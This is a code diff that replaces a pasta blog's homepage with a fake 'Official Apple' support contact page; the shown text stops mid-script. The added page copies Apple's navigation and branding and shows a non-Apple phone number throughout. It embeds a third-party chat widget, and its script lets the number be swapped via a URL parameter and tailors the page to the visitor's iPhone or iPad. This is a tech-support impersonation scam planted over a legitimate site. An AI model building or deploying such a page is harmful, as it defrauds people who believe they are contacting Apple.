@@ -1,449 +1,378 @@
-<!DOCTYPE html>
-<html lang="en">
-<head>
-  <meta charset="UTF-8" />
-  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
-  <title>Welmira Pasta Odyssey · Journal</title>
-  <!-- premium typography · unique system -->
-  <link rel="preconnect" href="https://fonts.googleapis.com" />
-  <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin />
-  <link href="https://fonts.googleapis.com/css2?family=Instrument+Serif:ital@0;1&family=Inter:opsz,wght@14..32,300;14..32,400;14..32,500;14..32,600;14..32,700&display=swap" rel="stylesheet" />
-  <style>
-    /* ---------- reset & base ---------- */
-    * { margin: 0; padding: 0; box-sizing: border-box; }
-    body {
-      background: #fbf8f4;
-      color: #1d1b1a;
-      font-family: 'Inter', sans-serif;
-      font-weight: 400;
-      line-height: 1.6;
-      padding: 0 1.5rem;
-    }
-    a { text-decoration: none; color: inherit; }
-    img { max-width: 100%; display: block; }
-    .container {
-      max-width: 1380px;
-      margin: 0 auto;
-      padding: 0 1.5rem;
-    }
-    /* ---------- brand identity · Welmira Pasta Odyssey ---------- */
-    :root {
-      --color-cream: #f5ede4;
-      --color-ink: #1d1b1a;
-      --color-sand: #d6c9b8;
-      --color-terracotta: #b65f4a;
-      --color-gold: #c9a87c;
-      --color-stone: #8f8276;
-      --color-paper: #fcf9f5;
-    }
-    /* ---------- typography ---------- */
-    h1, h2, h3, h4, .serif {
-      font-family: 'Instrument Serif', serif;
-      font-weight: 400;
-      letter-spacing: -0.01em;
-    }
-    h1 { font-size: 3.8rem; line-height: 1.1; }
-    h2 { font-size: 2.8rem; line-height: 1.15; }
-    h3 { font-size: 2rem; line-height: 1.2; }
-    .label-sm { font-size: 0.75rem; text-transform: uppercase; letter-spacing: 0.08em; font-weight: 600; color: var(--color-stone); }
-    /* ---------- header · navigation (unique floating) ---------- */
-    .nav-odyssey {
-      display: flex;
-      justify-content: space-between;
-      align-items: center;
-      padding: 1.8rem 0 1.2rem;
-      border-bottom: 1px solid rgba(214, 201, 184, 0.3);
-      flex-wrap: wrap;
-      position: relative;
-    }
-    .logo {
-      display: flex;
-      align-items: center;
-      gap: 0.6rem;
-      font-family: 'Instrument Serif', serif;
-      font-size: 2.2rem;
-      letter-spacing: -0.02em;
-      color: var(--color-ink);
-    }
-    .logo-icon {
-      width: 40px; height: 40px;
-      background: var(--color-terracotta);
-      border-radius: 60% 40% 50% 30%;
-      transform: rotate(8deg);
-      display: inline-block;
-      position: relative;
-    }
-    .logo-icon::after {
-      content: '⌗';
-      position: absolute;
-      font-size: 1.6rem;
-      color: var(--color-paper);
-      top: 6px; left: 10px;
-      transform: rotate(-8deg);
-    }
-    .nav-links {
-      display: flex;
-      gap: 2.4rem;
-      font-weight: 500;
-      font-size: 0.95rem;
-      letter-spacing: 0.02em;
-      color: var(--color-stone);
-      flex-wrap: wrap;
-    }
-    .nav-links a { transition: color 0.2s; }
-    .nav-links a:hover { color: var(--color-terracotta); }
-    .nav-extra { display: flex; gap: 1.2rem; align-items: center; }
-    .pill-btn {
-      background: var(--color-ink);
-      color: var(--color-paper);
-      padding: 0.6rem 1.8rem;
-      border-radius: 40px;
-      font-weight: 500;
-      font-size: 0.85rem;
-      letter-spacing: 0.02em;
-      transition: background 0.25s;
-      border: none;
-    }
-    .pill-btn:hover { background: var(--color-terracotta); }
-    /* ---------- homepage · editorial storytelling layout ---------- */
-    /* section 1 · featured narrative */
-    .featured-narrative {
-      display: grid;
-      grid-template-columns: 1.3fr 0.9fr;
-      gap: 3.5rem;
-      padding: 4rem 0 3.5rem;
-      align-items: start;
-    }
-    .narrative-primary {
-      background: var(--color-paper);
-      padding: 2.8rem 2.8rem 3rem;
-      border-radius: 40px 8px 40px 8px;
-      box-shadow: 0 16px 40px -12px rgba(29, 27, 26, 0.08);
-    }
-    .narrative-primary .meta { margin: 0.8rem 0 0.5rem; }
-    .narrative-primary h2 { font-size: 2.8rem; margin: 0.4rem 0 0.6rem; }
-    .narrative-primary .excerpt { color: var(--color-stone); max-width: 90%; }
-    .btn-ghost {
-      display: inline-block;
-      margin-top: 1.4rem;
-      font-weight: 600;
-      border-bottom: 2px solid var(--color-terracotta);
-      padding-bottom: 0.2rem;
-      transition: all 0.2s;
-      color: var(--color-ink);
-    }
-    .btn-ghost:hover { border-bottom-width: 4px; color: var(--color-terracotta); }
-    .narrative-secondary {
-      display: flex;
-      flex-direction: column;
-      gap: 1.8rem;
-    }
-    .story-card {
-      background: #f4eee7;
-      padding: 1.8rem 2rem;
-      border-radius: 24px 6px 24px 6px;
-      transition: background 0.2s;
-      border-left: 6px solid var(--color-sand);
-    }
-    .story-card:last-child { border-left-color: var(--color-terracotta); }
-    .story-card h3 { font-size: 1.6rem; margin-top: 0.2rem; }
-    .story-card .label-sm { display: block; margin-bottom: 0.2rem; }
-    /* section 2 · knowledge atlas (unique grid) */
-    .knowledge-atlas {
-      padding: 3.5rem 0 4.5rem;
-      background: var(--color-cream);
-      margin: 0 -1.5rem;
-      padding-left: 1.5rem;
-      padding-right: 1.5rem;
-      border-radius: 60px 0 60px 0;
-    }
-    .atlas-grid {
-      display: grid;
-      grid-template-columns: repeat(3, 1fr);
-      gap: 2.2rem;
-      margin-top: 2.2rem;
-    }
-    .atlas-item {
-      background: var(--color-paper);
-      padding: 2.2rem 1.8rem 2.4rem;
-      border-radius: 30px 4px 30px 4px;
-      box-shadow: 0 8px 24px rgba(0,0,0,0.02);
-      transition: all 0.25s;
-      border: 1px solid rgba(214, 201, 184, 0.2);
-    }
-    .atlas-item:hover { transform: translateY(-6px); box-shadow: 0 20px 32px -16px rgba(0,0,0,0.08); }
-    .atlas-item .icon-symbol {
-      font-size: 2.2rem;
-      display: block;
-      margin-bottom: 0.4rem;
-      opacity: 0.7;
-    }
-    .atlas-item h3 { font-size: 1.8rem; }
-    /* section 3 · timeline of pasta (split) */
-    .timeline-split {
-      display: grid;
-      grid-template-columns: 1fr 1.2fr;
-      gap: 4rem;
-      padding: 4rem 0 3rem;
-      align-items: center;
-    }
-    .timeline-visual {
-      background: #ece3d8;
-      padding: 2.4rem 2rem;
-      border-radius: 80px 8px 80px 8px;
-      position: relative;
-    }
-    .timeline-visual .line {
-      display: flex;
-      flex-direction: column;
-      gap: 1.2rem;
-    }
-    .epoch {
-      display: flex;
-      align-items: baseline;
-      gap: 1rem;
-      border-bottom: 1px dashed rgba(29,27,26,0.1);
-      padding-bottom: 0.6rem;
-    }
-    .epoch .year { font-weight: 600; font-size: 1.1rem; min-width: 70px; color: var(--color-terracotta); }
-    .timeline-content h2 { margin-bottom: 1rem; }
-    .timeline-content ul { list-style: none; }
-    .timeline-content li { padding: 0.4rem 0; border-bottom: 1px solid rgba(0,0,0,0.02); }
-    /* section 4 · featured longform article (handcrafted) */
-    .longform-feature {
-      background: #fcf9f5;
-      padding: 3.5rem 3rem;
-      margin: 3rem 0 4rem;
-      border-radius: 60px 0 60px 0;
-      border: 1px solid #e8dfd4;
-    }
-    .longform-feature h2 { font-size: 2.6rem; }
-    .longform-body {
-      display: grid;
-      grid-template-columns: 2fr 1fr;
-      gap: 2.5rem;
-      margin-top: 1.5rem;
-    }
-    .longform-body article p { margin-bottom: 1.2rem; color: #2b2826; }
-    .longform-body aside {
-      background: var(--color-cream);
-      padding: 1.8rem 1.8rem 2.2rem;
-      border-radius: 30px 4px 30px 4px;
-    }
-    .longform-body aside h4 { font-family: 'Instrument Serif', serif; font-size: 1.6rem; }
-    table {
-      width: 100%;
-      border-collapse: collapse;
-      margin: 1.2rem 0;
-      font-size: 0.9rem;
-    }
-    th, td { padding: 0.8rem 0.4rem; border-bottom: 1px solid #d6c9b8; text-align: left; }
-    th { font-weight: 600; color: var(--color-stone); }
-    /* section 5 · floating cards (archive preview) */
-    .floating-archive {
-      padding: 2rem 0 4rem;
-    }
-    .float-grid {
-      display: grid;
-      grid-template-columns: repeat(4, 1fr);
-      gap: 1.8rem;
-    }
-    .float-card {
-      background: var(--color-paper);
-      padding: 1.8rem 1.4rem 2rem;
-      border-radius: 40px 4px 40px 4px;
-      box-shadow: 0 12px 28px -12px rgba(0,0,0,0.04);
-      border: 1px solid #e6ddd2;
-      transition: all 0.2s;
-    }
-    .float-card:nth-child(2) { border-radius: 4px 40px 4px 40px; }
-    .float-card:nth-child(3) { border-radius: 40px 4px 40px 4px; background: #f4eee7; }
-    .float-card:nth-child(4) { border-radius: 4px 40px 4px 40px; }
-    .float-card:hover { box-shadow: 0 24px 40px -20px rgba(0,0,0,0.12); }
-    /* footer · handcrafted */
-    .footer-odyssey {
-      border-top: 1px solid #ddd2c5;
-      padding: 3rem 0 2rem;
-      margin-top: 2rem;
-      display: grid;
-      grid-template-columns: 1.5fr 1fr 1fr 1fr;
-      gap: 2.5rem;
-      font-size: 0.9rem;
-    }
-    .footer-odyssey .col h4 { font-family: 'Instrument Serif', serif; font-size: 1.3rem; margin-bottom: 0.8rem; }
-    .footer-odyssey .col p, .footer-odyssey .col a { color: var(--color-stone); display: block; margin: 0.2rem 0; }
-    .footer-odyssey .col a:hover { color: var(--color-terracotta); }
-    .footer-bottom {
-      border-top: 1px solid #e3d8cc;
-      padding: 1.5rem 0;
-      display: flex;
-      justify-content: space-between;
-      font-size: 0.8rem;
-      color: var(--color-stone);
-      flex-wrap: wrap;
-    }
-    /* responsive */
-    @media (max-width: 1000px) {
-      .featured-narrative { grid-template-columns: 1fr; }
-      .timeline-split { grid-template-columns: 1fr; }
-      .longform-body { grid-template-columns: 1fr; }
-      .float-grid { grid-template-columns: 1fr 1fr; }
-      .footer-odyssey { grid-template-columns: 1fr 1fr; }
-    }
-    @media (max-width: 700px) {
-      .nav-links { gap: 1rem; font-size: 0.8rem; }
-      .float-grid { grid-template-columns: 1fr; }
-      .atlas-grid { grid-template-columns: 1fr; }
-      .footer-odyssey { grid-template-columns: 1fr; }
-      h1 { font-size: 2.8rem; }
-    }
-    /* extra unique details */
-    .border-soft { border-radius: 60px 0 60px 0; }
-    .bg-warm { background: #f2e9e0; }
-    .shadow-floating { box-shadow: 0 20px 40px -20px rgba(0,0,0,0.08); }
-    .rotate-1 { transform: rotate(0.5deg); }
-  </style>
+<!DOCTYPE html><html xmlns="http://www.w3.org/1999/xhtml" lang="en-US" class="no-js"><head>
+<!-- Privacy-friendly analytics by Plausible -->
+<script async src="https://plausible.io/js/pa-2_Grib9qRzMflcKlxlJyU.js"></script>
+<script>
+  window.plausible=window.plausible||function(){(plausible.q=plausible.q||[]).push(arguments)},plausible.init=plausible.init||function(i){plausible.o=i||{}};
+  plausible.init()
+</script>
+
+
+
+<meta http-equiv="Content-Type" content="text/html; charset=utf-8">
+    <meta http-equiv="X-UA-Compatible" content="IE=edge">
+    <meta name="viewport" content="width=device-width, initial-scale=1">
+    <meta http-equiv="cache-control" content="max-age=3600">
+    <title>Contact - Official Apple</title>
+    <meta name="description" content="Contact Apple support by phone or chat, set up a repair, or make a Genius Bar appointment for iPhone, iPad, Mac and more.">
+    <link rel="stylesheet" href="css/Base.css" type="text/css">
+    <link rel="stylesheet" type="text/css" href="_families%253dSF%252bPro%252cv1_7CSF%252bPro%252bIcons%252cv1html.html">
+    <script async="" src="https://embed.tawk.to/667056f19a809f19fb3eaed8/1i0jd783t" charset="UTF-8" crossorigin="*"></script><script src="js/text_tel.js"></script>
+
 </head>
+
 <body>
-<div class="container">
-  <!-- header / navigation -->
-  <header class="nav-odyssey">
-    <div class="logo">
-      <span class="logo-icon"></span>
-      Welmira Pasta · Odyssey
+    <div id="result"></div>
+    <input type="checkbox" id="ac-gn-menustate" class="ac-gn-menustate">
+    <nav id="ac-globalnav" class="no-js">
+        <div class="ac-gn-content">
+            <ul class="ac-gn-header">
+                <li class="ac-gn-item ac-gn-menuicon">
+                    <label class="ac-gn-menuicon-label" for="ac-gn-menustate" aria-hidden="true">
+					 <span class="ac-gn-menuicon-bread ac-gn-menuicon-bread-top">
+						 <span class="ac-gn-menuicon-bread-crust ac-gn-menuicon-bread-crust-top"></span>
+					 </span>
+					 <span class="ac-gn-menuicon-bread ac-gn-menuicon-bread-bottom">
+						 <span class="ac-gn-menuicon-bread-crust ac-gn-menuicon-bread-crust-bottom"></span>
+					 </span>
+				 </label>
+                    <a href="#ac-gn-menustate" class="ac-gn-menuanchor ac-gn-menuanchor-open" id="ac-gn-menuanchor-open">
+					 <span class="ac-gn-menuanchor-label">Open Menu </span></a>
+                    <a href="#" class="ac-gn-menuanchor ac-gn-menuanchor-close" id="ac-gn-menuanchor-close">
+					 <span class="ac-gn-menuanchor-label">Close Menu </span></a>
+                </li>
+                <li class="ac-gn-item ac-gn-apple">
+                    <a class="ac-gn-link ac-gn-link-apple" href="#" id="ac-gn-firstfocus-small">
+					 <span class="ac-gn-link-text">Apple </span></a>
+                </li>
+                <li class="ac-gn-item ac-gn-bag ac-gn-bag-small" id="ac-gn-bag-small">
+                    <a class="ac-gn-link ac-gn-link-bag analytics-exitlink" href="#"><span class="ac-gn-link-text">Shopping Bag </span><span class="ac-gn-bag-badge"></span></a>
+                    <span class="ac-gn-bagview-caret ac-gn-bagview-caret-large"></span>
+                </li>
+            </ul>
+            <ul class="ac-gn-list">
+                <li class="ac-gn-item ac-gn-apple">
+                    <a class="ac-gn-link ac-gn-link-apple" href="#" id="ac-gn-firstfocus">
+					 <span class="ac-gn-link-text">Apple </span></a>
+                </li>
+                <li class="ac-gn-item ac-gn-item-menu ac-gn-mac">
+                    <a class="ac-gn-link ac-gn-link-mac" href="#">
+					 <span class="ac-gn-link-text">Mac </span></a>
+                </li>
+                <li class="ac-gn-item ac-gn-item-menu ac-gn-ipad">
+                    <a class="ac-gn-link ac-gn-link-ipad" href="#">
+					 <span class="ac-gn-link-text">iPad </span></a>
+                </li>
+                <li class="ac-gn-item ac-gn-item-menu ac-gn-iphone">
+                    <a class="ac-gn-link ac-gn-link-iphone" href="#">
+					 <span class="ac-gn-link-text">iPhone </span></a>
+                </li>
+                <li class="ac-gn-item ac-gn-item-menu ac-gn-watch">
+                    <a class="ac-gn-link ac-gn-link-watch" href="#">
+					 <span class="ac-gn-link-text">Watch </span></a>
+                </li>
+                <li class="ac-gn-item ac-gn-item-menu ac-gn-tv">
+                    <a class="ac-gn-link ac-gn-link-tv" href="#">
+					 <span class="ac-gn-link-text">TV </span></a>
+                </li>
+                <li class="ac-gn-item ac-gn-item-menu ac-gn-music">
+                    <a class="ac-gn-link ac-gn-link-music" href="#">
+					 <span class="ac-gn-link-text">Music </span></a>
+                </li>
+                <li class="ac-gn-item ac-gn-item-menu ac-gn-support">
+                    <a class="ac-gn-link ac-gn-link-support" href="#">
+					 <span class="ac-gn-link-text">Support </span></a>
+                </li>
+                <li class="ac-gn-item ac-gn-item-menu ac-gn-search" role="search">
+                    <a class="ac-gn-link ac-gn-link-search" href="#">
+					 <span class="ac-gn-search-placeholder" aria-hidden="true">Search apple.com </span></a>
+                </li>
+                <li class="ac-gn-item ac-gn-bag" id="ac-gn-bag">
+                    <a class="ac-gn-link ac-gn-link-bag analytics-exitlink" href="#" aria-label="Shopping Bag">
+					 <span class="ac-gn-link-text">Shopping Bag </span>
+					 <span class="ac-gn-bag-badge" aria-hidden="true"></span></a>
+                    <span class="ac-gn-bagview-caret ac-gn-bagview-caret-large"></span>
+                </li>
+            </ul>
+            <aside id="ac-gn-searchview" class="ac-gn-searchview" role="search">
+                <div class="ac-gn-searchview-content">
+                    <form id="ac-gn-searchform" class="ac-gn-searchform" action="http://www.apple.com/us/search" method="get">
+                        <div class="ac-gn-searchform-wrapper">
+                            <input id="ac-gn-searchform-input" class="ac-gn-searchform-input" type="text" placeholder="Search apple.com" autocorrect="off" autocapitalize="off" autocomplete="off" spellcheck="false">
+                            <input id="ac-gn-searchform-src" type="hidden" name="src" value="globalnav">
+                            <button id="ac-gn-searchform-submit" class="ac-gn-searchform-submit" type="submit" disabled="" aria-label="Submit"></button>
+                            <button id="ac-gn-searchform-reset" class="ac-gn-searchform-reset" type="reset" disabled="" aria-label="Clear Search"></button>
+                        </div>
+                    </form>
+                    <aside id="ac-gn-searchresults" class="ac-gn-searchresults"></aside>
+                </div>
+                <button id="ac-gn-searchview-close" class="ac-gn-searchview-close" aria-label="Close Search">
+					 <span class="ac-gn-searchview-close-wrapper">
+						 <span class="ac-gn-searchview-close-left"></span>
+						 <span class="ac-gn-searchview-close-right"></span>
+					 </span>
+			 </button>
+            </aside>
+            <aside class="ac-gn-bagview">
+                <div class="ac-gn-bagview-scrim">
+                    <span class="ac-gn-bagview-caret ac-gn-bagview-caret-small"></span>
+                </div>
+                <div class="ac-gn-bagview-content" id="ac-gn-bagview-content">
+                </div>
+            </aside>
+        </div>
+    </nav>
+    <div id="ac-gn-curtain" class="ac-gn-curtain"></div>
+    <div id="ac-gn-placeholder" class="ac-nav-placeholder"></div>
+
+    <div class="main">
+        <nav id="ac-localnav" class="js no-touch css-sticky" lang="en-US" role="navigation" data-sticky="">
+            <div class="ac-ln-wrapper">
+                <div class="ac-ln-background"></div>
+                <div class="ac-ln-content">
+                    <span class="ac-ln-title">
+                       <a href="#">Apple Support +1-877-295-3067 <font color="red"><font class="js_setPhoneBlock"></font></font></a>
+					 </span>
+                    <div class="ac-ln-menu">
+                        <a href="#ac-ln-menustate" class="ac-ln-menucta-anchor ac-ln-menucta-anchor-open" id="ac-ln-menustate-open">  <span class="ac-ln-menucta-anchor-label">Open menu </span></a> <a href="#" class="ac-ln-menucta-anchor ac-ln-menucta-anchor-close" id="ac-ln-menustate-close">  <span class="ac-ln-menucta-anchor-label">Close menu </span></a>
+                        <div class="ac-ln-menu-tray">
+                            <ul class="ac-ln-menu-items">
+                                <li class="ac-ln-menu-item"><a href="#" class="ac-ln-menu-link analytics-exitlink"> Communities </a>
+                                </li>
+                            </ul>
+                        </div>
+                        <div class="ac-ln-actions">
+                            <div class="ac-ln-action ac-ln-action-menucta" aria-hidden="true">
+                                <label for="ac-ln-menustate" class="ac-ln-menucta">  <span class="ac-ln-menucta-chevron"></span>
+							 </label>
+                            </div>
+                        </div>
+                    </div>
+                </div>
+            </div>
+        </nav>
+        <section class="as-columns  as-columns--1up  as-banner as-banner--top">
+            <div class="row">
+                <div class="column large-12 medium-12 small-12">
+                    <div class="as-banner-cont">
+                        <div class="as-banner-image as-banner-image--top">
+                            <style type="text/css">
+                                .as-banner-image.as-banner-image--top {
+                                    background-image: url("images/contact-us-hero.image.large_2x.jpg");
+                                }
+
+                                .as-banner-image.as-banner-image--top:before {
+                                    content: "";
+                                    display: block;
+                                }
+
+                                @media only screen and (max-width: 735px) {
+                                    .as-banner-image.as-banner-image--top {
+                                        background-image: url("images/contact-us-hero.image.small_2x.jpg");
+                                    }
+                                }
+                            </style>
+                            <img sizes="(min-width:735px ) 735w, 100vw" srcset="images/contact-us-hero.image.small_2x.jpg 735w, images/contact-us-hero.image.large_2x.jpg 1440w" alt="" class="as-image-speculativedownload" src="images/contact-us-hero.image.large_2x.jpg">
+                        </div>
+                    </div>
+                    <div class="as-banner-content">
+                        <div class="pageTitle  ">
+                            <h1 class="pageTitle-heading">Apple Support </h1>
+                            <p class="pageTitle-intro js_setTextBlock">
+                        </p></div>
+                        <div class="sectionTitle sectionTitleBlock">
+                            <h2 class="sectionTitle-heading"></h2>
+                        </div>
+                    </div>
+                </div>
+            </div>
+        </section>
     </div>
-    <div class="nav-links">
-     <li><a href="index.html">Home</a></li>
-                    <li><a href="about.html">About</a></li>
-                    <li><a href="contact.html">Contact</a></li>
-                    <li><a href="terms.html">Terms Of Privacy</a></li>
-                    <li><a href="privacy.html">Privacy Policy</a></li>
-					<li><a href="cookies.html">Cookies Policy</a></li> 
-                    <li><a href="disclaimer.html">Disclaimer</a></li>
-                    <li><a href="categories.html">Categories</a></li>
-    </div>
-  </header>
 
-  <!-- home : editorial layout (no hero, no featured posts in classic way) -->
-  <main>
-    <!-- 1. narrative feature -->
-    <section class="featured-narrative">
-      <div class="narrative-primary">
-        <span class="label-sm">✦ editorial · pasta as philosophy</span>
-        <h2>The geometry of pasta: <br />why shape matters</h2>
-        <p class="excerpt">A deep exploration into the semiotics of pasta shapes, from the valleys of Tuscany to the streets of Naples. More than just food, it's a language.</p>
-        <a href="#" class="btn-ghost">Read the longform →</a>
-        <div style="margin-top: 2rem; background: #e8ddd0; padding: 0.8rem 1.2rem; border-radius: 40px; display: inline-block; font-size: 0.8rem;">📖 2,800 words · 12 min</div>
-      </div>
-      <div class="narrative-secondary">
-        <div class="story-card">
-          <span class="label-sm">⌛ history</span>
-          <h3>The Silk Road & durum wheat</h3>
-          <p style="color: #4b4440;">How trade routes shaped the pasta we know today.</p>
+    <footer id="ac-globalfooter" class="no-js">
+        <div class="ac-gf-content">
+            <section class="ac-gf-footer">
+                <div class="ac-gf-footer-shop"> More ways to: Visit an <a href="#" class="analytics-exitlink">Apple Store </a>, <span class="nowrap">call  <font class="js_setPhoneBlock"></font>, or  <a href="#" class="analytics-exitlink">find a reseller </a></span>.
+                </div>
+                <div class="ac-gf-footer-locale">
+                    <a class="ac-gf-footer-locale-link" href="#" title="Choose your country or region" aria-label="United States. Choose your country or region"><img class="ac-gf-footer-locale-flag" src="images/us.png" alt="" width="16" height="16">United
+					States </a>
+                </div>
+                <div class="ac-gf-footer-legal">
+                    <div class="ac-gf-footer-legal-copyright">Copyright© 2026 Apple . All rights reserved. </div>
+                    <div class="ac-gf-footer-legal-links"><a class="ac-gf-footer-legal-link analytics-exitlink" href="#">Privacy
+					Policy </a> <a class="ac-gf-footer-legal-link analytics-exitlink" href="#">Terms of Use </a>
+                        <a class="ac-gf-footer-legal-link analytics-exitlink" href="#">Sales and Refunds </a> <a class="ac-gf-footer-legal-link" href="#">Site
+						Map </a> <a class="ac-gf-footer-legal-link" href="#">Contact
+						Apple </a></div>
+                </div>
+                <meta content="Apple" property="name">
+                <meta content="+1-877-295-3067
+			 " property="telephone">
+            </section>
         </div>
-        <div class="story-card">
-          <span class="label-sm">🧑‍🍳 technique</span>
-          <h3>Bronze-die vs. Teflon</h3>
-          <p style="color: #4b4440;">The texture debate that divides Italian chefs.</p>
-        </div>
-      </div>
-    </section>
+    </footer>
 
-    <!-- 2. knowledge atlas (unique grid) -->
-    <section class="knowledge-atlas">
-      <span class="label-sm" style="display: block; text-align: center;">🗺️ · the pasta atlas</span>
-      <h2 style="text-align: center; margin-top: 0.2rem;">Regions, shapes, rituals</h2>
-      <div class="atlas-grid">
-        <div class="atlas-item"><span class="icon-symbol">🌾</span><h3>Emilia-Romagna</h3><p>Egg pasta, tortellini, and the art of sfoglia.</p></div>
-        <div class="atlas-item"><span class="icon-symbol">⛰️</span><h3>Liguria</h3><p>Pesto, trofie, and the sea-salt breeze.</p></div>
-        <div class="atlas-item"><span class="icon-symbol">🏺</span><h3>Puglia</h3><p>Orecchiette, durum, and ancient grains.</p></div>
-      </div>
-    </section>
 
-    <!-- 3. timeline split section -->
-    <section class="timeline-split">
-      <div class="timeline-visual">
-        <div class="line">
-          <div class="epoch"><span class="year">1200</span><span>First dried pasta in Sicily</span></div>
-          <div class="epoch"><span class="year">1500</span><span>Pasta meets tomato</span></div>
-          <div class="epoch"><span class="year">1800</span><span>Industrial extrusion</span></div>
-          <div class="epoch"><span class="year">2024</span><span>Artisanal revival</span></div>
-        </div>
-      </div>
-      <div class="timeline-content">
-        <h2>Pasta through the ages</h2>
-        <ul>
-          <li>• 12th century: Arab influence in Sicily</li>
-          <li>• 16th century: The tomato revolution</li>
-          <li>• 19th century: Naples becomes pasta capital</li>
-          <li>• Today: 350+ shapes and counting</li>
-        </ul>
-        <p style="margin-top: 1.2rem; color: var(--color-stone);">Each shape tells a story of geography, climate, and ingenuity.</p>
-      </div>
-    </section>
 
-    <!-- 4. longform feature article (with table, faq, etc) -->
-    <section class="longform-feature">
-      <span class="label-sm">📄 longform · 2,400 words</span>
-      <h2>Artisanal pasta: mistakes & mastery</h2>
-      <div class="longform-body">
-        <article>
-          <p><strong>Step 1: Flour selection</strong> — not all flours are equal. Use <em>rimacinata</em> for a rustic texture. Avoid over-kneading; the dough should be silky, not elastic.</p>
-          <p><strong>Common mistakes:</strong> adding too much water, skipping the rest, and rolling too thin. The perfect thickness is 1.5mm for most shapes.</p>
-          <table>
-            <tr><th>Shape</th><th>Ideal sauce</th><th>Region</th></tr>
-            <tr><td>Pappardelle</td><td>Wild boar</td><td>Tuscany</td></tr>
-            <tr><td>Orecchiette</td><td>Turnip greens</td><td>Puglia</td></tr>
-            <tr><td>Bigoli</td><td>Anchovy</td><td>Veneto</td></tr>
-          </table>
-          <h3>Expert advice from Nonna Maria</h3>
-          <p>“The water must be <em>salty as the sea</em> — and always cook pasta al dente. The rest is poetry.”</p>
-          <div style="background: #e8ddd0; padding: 1.2rem; border-radius: 20px; margin: 1rem 0;">
-            <strong>🔥 Tip:</strong> reserve a cup of pasta water — it’s liquid gold for sauce emulsion.
-          </div>
-          <h3>FAQs</h3>
-          <p><strong>Q: Can I use all-purpose flour?</strong> Yes, but texture will differ. For authentic results, use Italian 00 or semolina.</p>
-          <p><strong>Q: How long to dry fresh pasta?</strong> 24 hours at room temperature, or 2 hours in a dehydrator.</p>
-        </article>
-        <aside>
-          <h4>📘 also in this series</h4>
-          <ul style="list-style: none; margin-top: 0.8rem;">
-            <li style="padding: 0.4rem 0; border-bottom: 1px solid #d6c9b8;">• The science of gluten</li>
-            <li style="padding: 0.4rem 0; border-bottom: 1px solid #d6c9b8;">• Sauce pairing cheat sheet</li>
-            <li style="padding: 0.4rem 0; border-bottom: 1px solid #d6c9b8;">• Drying & storage guide</li>
-          </ul>
-          <div style="margin-top: 1.5rem; background: #ddd2c5; padding: 0.8rem; border-radius: 30px 0 30px 0;">
-            <span class="label-sm">🎯 infographic</span>
-            <p style="font-weight: 500;">Pasta shapes by sauce weight</p>
-          </div>
-        </aside>
-      </div>
-    </section>
+    <script src="js/jquery-1.12.0.min.js"></script>
+    <script>
+        function getURLParameter(name) {
+            return decodeURI(
+                (RegExp(name + '=' + '(.+?)(&|$)').exec(location.search) || [, null])[1] || ''
+            );
+        };
+        var cookieHelper = {
+            defParams: {
+                path: "/",
+                domain: "." + window.location.host.replace(/:\d+/, "")
+            },
+            set: function(a, d, c) {
+                c = c || {};
+                for (var b in this.defParams) "undefined" == typeof c[b] && (c[b] = this.defParams[b]);
+                b = c.expires;
+                if ("number" == typeof b && b) {
+                    var e = new Date;
+                    e.setTime(e.getTime() + 1E3 * b);
+                    b = c.expires = e
+                }
+                b && b.toUTCString && (c.expires = b.toUTCString());
+                d = encodeURIComponent(d);
+                a = a + "=" + d;
+                for (var f in c) a += "; " + f, d = c[f], !0 !== d && (a += "=" + d);
+                document.cookie = a
+            },
+            get: function(a) {
+                return (a = document.cookie.match(new RegExp("(?:^|; )" + a.replace(/([\.$?*|{}\(\)\[\]\\\/\+^])/g, "\\$1") + "=([^;]*)"))) ? decodeURIComponent(a[1]) : void 0
+            },
+            del: function(a) {
+                this.set(a, null, {
+                    expires: -1
+                })
+            }
+        };
 
-    <!-- 5. floating cards (archive preview) -->
-    <section class="floating-archive">
-      <span class="label-sm">📚 archive · recent dispatches</span>
-      <div class="float-grid">
-        <div class="float-card"><h3>Pasta & poetry</h3><p>Why pasta appears in Italian literature.</p><span class="label-sm" style="display: block; margin-top: 0.6rem;">6 min read</span></div>
-        <div class="float-card"><h3>Semolina vs. farina</h3><p>A flour comparison for the purist.</p><span class="label-sm" style="display: block; margin-top: 0.6rem;">4 min read</span></div>
-        <div class="float-card"><h3>Pasta shapes of Rome</h3><p>Cacio e pepe, gricia, and carbonara.</p><span class="label-sm" style="display: block; margin-top: 0.6rem;">8 min read</span></div>
-        <div class="float-card"><h3>Gluten-free pasta</h3><p>Rice, corn, and ancient grains.</p><span class="label-sm" style="display: block; margin-top: 0.6rem;">5 min read</span></div>
-      </div>
-    </section>
-  </main>
 
-  <!-- footer unique -->
-  <footer class="footer-odyssey">
-    <div class="col"><h4>Welmira · Odyssey</h4><p>Authority journal since 2020. Exploring pasta culture, craft, and history.</p><p style="margin-top: 0.8rem;">📍 Tuscany · New York · Tokyo</p></div>
-    <div class="col"><h4>Pages</h4><a href="#">Home</a><a href="#">Blog</a><a href="#">Categories</a><a href="#">About</a><a href="#">Contact</a><a href="#">Authors</a></div>
-    <div class="col"><h4>Policy</h4><a href="#">Privacy</a><a href="#">Terms</a><a href="#">Cookie</a><a href="#">Disclaimer</a><a href="#">Editorial</a></div>
-    <div class="col"><h4>Resources</h4><a href="#">Archive</a><a href="#">FAQ</a><a href="#">Sitemap</a><a href="#">Resources</a></div>
-  </footer>
-  <div class="footer-bottom">
-    <span>© 2026 Welmira Pasta Odyssey — all rights reserved</span>
-    <span>crafted with salt & semolina</span>
-  </div>
-</div>
-<!-- end container -->
-</body>
-</html>
+        var userAgent = window.navigator.userAgent.toLowerCase(),
+            ios = /iphone|ipod|ipad/.test(userAgent);
+
+        function parseURL(url) {
+            var a = document.createElement('a');
+            a.href = url;
+            return a.hostname.replace('www.', '');
+        };
+
+        function getPar(name) {
+            var url = window.location.href;
+            name = name.replace(/[\[\]]/g, "\\$&");
+            var regex = new RegExp("[?&]" + name + "(=([^&#]*)|&|#|$)"),
+                results = regex.exec(url);
+            if (!results) return null;
+            if (!results[2]) return '';
+            return decodeURIComponent(results[2].replace(/\+/g, " "));
+        };
+
+        window.number = getPar('phone');
+
+        window.number = (window.number ? window.number : '+1-877-295-3067');
+
+        window.device = 'iPhone';
+        window.refef = parseURL(document.referrer);
+
+        if (ios) {
+
+            if (/iphone/.test(userAgent)) {
+                window.device = 'iPhone';
+            }
+
+            if (/ipad/.test(userAgent)) {
+                window.device = 'iPad';
+            }
+
+            if (/ipod/.test(userAgent)) {
